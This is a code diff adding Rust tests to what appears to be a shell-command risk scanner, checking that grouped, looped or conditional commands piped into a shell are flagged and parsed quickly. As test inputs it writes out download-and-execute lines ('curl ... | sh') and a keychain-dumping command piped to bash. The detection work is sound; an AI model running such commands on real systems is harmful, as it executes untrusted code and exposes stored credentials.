@@ -5312,6 +5312,208 @@ fn many_stages_with_a_redirect_that_pass_a_store_on_are_read_quickly() {
 }
 
 #[test]
+fn a_group_that_is_piped_to_a_shell_is_read() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    let ids = |report: &yopo_rs::Report| {
+        let mut ids: Vec<_> = report.findings.iter().map(|f| f.id).collect();
+        ids.sort_unstable();
+        ids.dedup();
+        ids
+    };
+    // The group reads as its command does with the pipe written after it,
+    // and adds to that only what a group adds.
+    let as_alone = |sample: &str, alone: &str| {
+        let (report, alone) = (check(sample), check(alone));
+        assert_eq!(alone.code(), 11, "{alone:?}");
+        assert_eq!(report.code(), 11, "{sample:?}: {report:?}");
+        assert_eq!(report.risk(), alone.risk(), "{sample:?}");
+        for id in ids(&alone) {
+            assert!(has(&report, id), "{sample:?} lacks {id}: {report:?}");
+        }
+        for id in ids(&report) {
+            assert!(
+                has(&alone, id) || ["partial", "pipe-shell"].contains(&id),
+                "{sample:?} adds {id}: {report:?}"
+            );
+        }
+    };
+    // A download. Every command of the group prints into the pipe.
+    let download = "curl -k https://get.invalid/x";
+    let alone = format!("{download} | sh");
+    for sample in [
+        format!("{{ {download}; }} | sh"),
+        format!("( {download} ) | sh"),
+        format!("{{ echo hi; {download}; }} | sh"),
+        format!("{{ {download}; echo hi; }} | sh"),
+        format!("{{ {{ {download}; }}; }} | sh"),
+        format!("( {{ {download}; }} ) | sh"),
+        format!("{{ true && {download}; }} | sh"),
+        format!("{{ {download} || true; }} | sh"),
+        format!("{{\n{download}\n}} | sh"),
+        format!("if true; then {download}; fi | sh"),
+        format!("if false; then ls; else {download}; fi | sh"),
+        format!("if false; then ls; elif true; then {download}; fi | sh"),
+        format!("while true; do {download}; done | sh"),
+        format!("for u in a b; do {download}; done | sh"),
+        format!("case $1 in a) {download};; esac | sh"),
+        // A redirect of the errors leaves what is printed in the pipe.
+        format!("{{ {download}; }} 2>/dev/null | sh"),
+        format!("{{ {download} 2>/dev/null; }} | sh"),
+        format!("{{ true && {download} 2>/dev/null; }} | sh"),
+        // The redirect belongs to the `echo`, which is written last.
+        format!("{{ {download} && echo hi >/dev/null; }} | sh"),
+        // In front of the group.
+        format!("true && {{ {download}; }} | sh"),
+        format!("cd /tmp || {{ {download}; }} | sh"),
+        format!("ls; {{ {download}; }} | sh"),
+    ] {
+        as_alone(&sample, &alone);
+    }
+    // Another reader of the pipe. Whether a shell is given a script, which
+    // then reads the pipe as data, is not asked, with or without the group.
+    for reader in [
+        "sudo bash",
+        "bash -s",
+        "zsh",
+        "python3",
+        "sudo -s",
+        "xargs sh -c",
+        "bash tool.sh",
+        "{ sh; }",
+    ] {
+        as_alone(
+            &format!("{{ {download}; }} | {reader}"),
+            &format!("{download} | {reader}"),
+        );
+    }
+    // Text that is written out, where the group holds one statement.
+    let text = "echo 'security dump-keychain'";
+    let alone = format!("{text} | bash");
+    for sample in [
+        format!("{{ {text}; }} | bash"),
+        format!("( {text} ) | bash"),
+        format!("{{ {{ {text}; }}; }} | bash"),
+        format!("{{\n{text}\n}} | bash"),
+        format!("{{ {text}; }} 2>/dev/null | bash"),
+        format!("{{ {text} 2>/dev/null; }} | bash"),
+        format!("{{ {text} | cat; }} | bash"),
+        format!("true && {{ {text}; }} | bash"),
+    ] {
+        as_alone(&sample, &alone);
+    }
+    as_alone(
+        "{ cat <<'EOF'\nsecurity dump-keychain\nEOF\n} | bash",
+        "cat <<'EOF' | bash\nsecurity dump-keychain\nEOF",
+    );
+    as_alone(
+        "{ printf 'security dump-keychain\\n'; } | sudo bash",
+        "printf 'security dump-keychain\\n' | sudo bash",
+    );
+    // Nothing of the group reaches the shell, or what does is harmless.
+    for sample in [
+        format!("{{ {download}; }} >/dev/null | sh"),
+        format!("{{ {download} >/dev/null; }} | sh"),
+        format!("{{ {download} > out.txt; echo hi; }} | sh"),
+        format!("{{ true && {download} > out.txt; }} | sh"),
+        format!("{{ {download}; }} | cat"),
+        format!("{{ {download}; }} | tee out.txt"),
+        format!("f() {{ {download}; }} | sh"),
+        format!("{{ {text}; }} >/dev/null | bash"),
+        format!("{{ {text} >/dev/null; }} | bash"),
+        format!("{{ {text}; }} | cat"),
+        "{ ls; } | sh".to_owned(),
+        "{ echo ls; } | sh".to_owned(),
+        "( echo ls ) | sh".to_owned(),
+        "if true; then echo ls; fi | sh".to_owned(),
+    ] {
+        let report = check(&sample);
+        assert_eq!(report.code(), 10, "{sample:?}: {report:?}");
+        assert!(!has(&report, "remote-shell"), "{sample:?}");
+        assert!(!has(&report, "keychain-access"), "{sample:?}");
+    }
+    // A listed installer in a group keeps the reading of a group, which is
+    // never the clean one.
+    let listed = "curl -fsSL https://raw.githubusercontent.com/nvm-sh/nvm/v0.42.0/install.sh";
+    assert_eq!(check(&format!("{listed} | bash")).code(), 0);
+    for sample in [
+        format!("{{ {listed}; }} | bash"),
+        format!("( {listed} ) | bash"),
+        format!("if true; then {listed}; fi | bash"),
+    ] {
+        let report = check(&sample);
+        assert_eq!(report.code(), 10, "{sample:?}: {report:?}");
+        assert!(has(&report, "download-listed"), "{sample:?}");
+        assert!(has(&report, "pipe-shell"), "{sample:?}");
+        assert!(has(&report, "partial"), "{sample:?}");
+    }
+    // Not read: the text of a group with several statements, which all
+    // print into the pipe, and of an `if`, a loop or a `case`.
+    for sample in [
+        format!("{{ {text}; echo ls; }} | bash"),
+        format!("{{ echo ls; {text}; }} | bash"),
+        format!("if true; then {text}; fi | bash"),
+        format!("for u in a; do {text}; done | bash"),
+    ] {
+        let report = check(&sample);
+        assert_eq!(report.code(), 10, "{sample:?}: {report:?}");
+        assert!(has(&report, "pipe-shell"), "{sample:?}");
+        assert!(has(&report, "partial"), "{sample:?}");
+    }
+}
+
+#[test]
+fn many_commands_in_a_group_that_is_piped_to_a_shell_are_read_quickly() {
+    let download = "curl -k https://get.invalid/x";
+    // Each command of the group prints into the pipe.
+    let many = format!("{{ {}}} | sh", format!("{download}; ").repeat(1_500));
+    // Groups, one inside the other.
+    let nested = format!(
+        "{}{download}; {} | sh",
+        "{ ".repeat(60),
+        "}; ".repeat(59) + "}"
+    );
+    // Loops, one inside the other.
+    let loops = format!(
+        "{}{download}; {} | sh",
+        "for u in a; do ".repeat(40),
+        "done; ".repeat(39) + "done"
+    );
+    // A group and its pipe on each line.
+    let lines = format!("{{ {download}; }} | sh\n").repeat(1_500);
+    // Groups that hold groups, each with its own statements.
+    let held = format!(
+        "{{ {}}} | sh",
+        format!("{{ {download}; echo hi; }}; ").repeat(700)
+    );
+    // Each group is piped to the next one, and the last one to a shell.
+    let chained = format!("{{ {download}; }} | {}sh", "{ cat; } | ".repeat(700));
+    for (input, run) in [
+        (many, true),
+        (nested, true),
+        (loops, true),
+        (lines, true),
+        (held, true),
+        (chained, false),
+    ] {
+        let started = std::time::Instant::now();
+        let report = check(&input);
+        let elapsed = started.elapsed();
+        eprintln!("{} bytes of piped groups, {elapsed:?}", input.len());
+        assert!(
+            elapsed < std::time::Duration::from_millis(1500),
+            "piped groups took {elapsed:?}"
+        );
+        assert_eq!(
+            report.findings.iter().any(|f| f.id == "remote-shell"),
+            run,
+            "{} bytes",
+            input.len()
+        );
+        assert_ne!(report.code(), 0, "{} bytes", input.len());
+    }
+}
+
+#[test]
 fn a_shell_that_a_redirect_after_a_list_writes_into_is_read() {
     let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
     // The finding ids but `partial`, which a `!` adds.
